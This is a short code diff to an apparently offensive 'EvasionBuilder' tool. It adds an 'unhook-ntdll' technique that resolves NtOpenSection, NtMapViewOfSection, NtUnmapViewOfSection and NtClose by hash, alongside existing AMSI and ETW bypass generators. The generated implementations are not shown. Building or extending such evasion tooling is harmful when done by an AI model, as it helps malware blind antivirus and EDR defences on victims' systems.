@@ -44,6 +44,10 @@ class EvasionBuilder:
             "AmsiScanBuffer": 0x0,
             "EtwEventWrite": 0x0,
             "NtFlushInstructionCache": 0x0,
+            "NtOpenSection": 0x0,
+            "NtMapViewOfSection": 0x0,
+            "NtUnmapViewOfSection": 0x0,
+            "NtClose": 0x0,
         }
 
         for name in hash_funcs:
@@ -54,6 +58,13 @@ class EvasionBuilder:
                 code.append(tech.generate_implementation(hash_funcs["AmsiScanBuffer"]))
             elif tech_name == "etw-bypass":
                 code.append(tech.generate_implementation(hash_funcs["EtwEventWrite"]))
+            elif tech_name == "unhook-ntdll":
+                code.append(tech.generate_implementation(
+                    hash_funcs["NtOpenSection"],
+                    hash_funcs["NtMapViewOfSection"],
+                    hash_funcs["NtUnmapViewOfSection"],
+                    hash_funcs["NtClose"]
+                ))
 
         return "\n".join(code)
 
